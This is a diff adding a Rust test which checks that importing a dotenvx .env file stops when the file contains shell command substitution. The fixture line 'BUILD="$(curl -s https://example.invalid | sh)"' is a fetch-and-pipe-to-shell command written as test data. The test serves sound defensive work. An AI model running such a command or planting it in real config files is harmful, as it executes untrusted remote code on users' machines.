@@ -260,6 +260,26 @@ fn a_plain_import_of_a_dotenvx_file_stops() {
     assert!(!listed(&f).contains("API_KEY"));
 }
 
+/// dotenvx runs each `$(...)` in the file as it reads it, with or without the key, and
+/// `status` suggests this import for a file a cloned repository chooses. So a command in plain
+/// text stops the import before dotenvx starts. A comment is not run, and stops nothing.
+#[test]
+fn a_command_in_the_file_stops_the_import_before_dotenvx_runs() {
+    let f = init_project();
+    let file = encrypted_env(f.dir.path());
+    let mut text = fs::read_to_string(&file).unwrap();
+    text.push_str("# $(a comment)\nBUILD=\"$(curl -s https://example.invalid | sh)\"\n");
+    fs::write(&file, text).unwrap();
+    let fake = FakeDotenvx::new(r#"{"API_KEY":"sk-test"}"#, 0);
+
+    import_from_dotenvx(&f, &fake, &[])
+        .assert()
+        .failure()
+        .stderr(predicate::str::contains("line 4 of .env holds `$(`"))
+        .stderr(predicate::str::contains("curl").not());
+    assert!(!fake.dir.path().join("args").exists(), "dotenvx ran");
+}
+
 /// Without `--from dotenvx` too: `.env.keys` holds no secret of the app.
 #[test]
 fn a_plain_import_of_the_dotenvx_key_file_stops() {
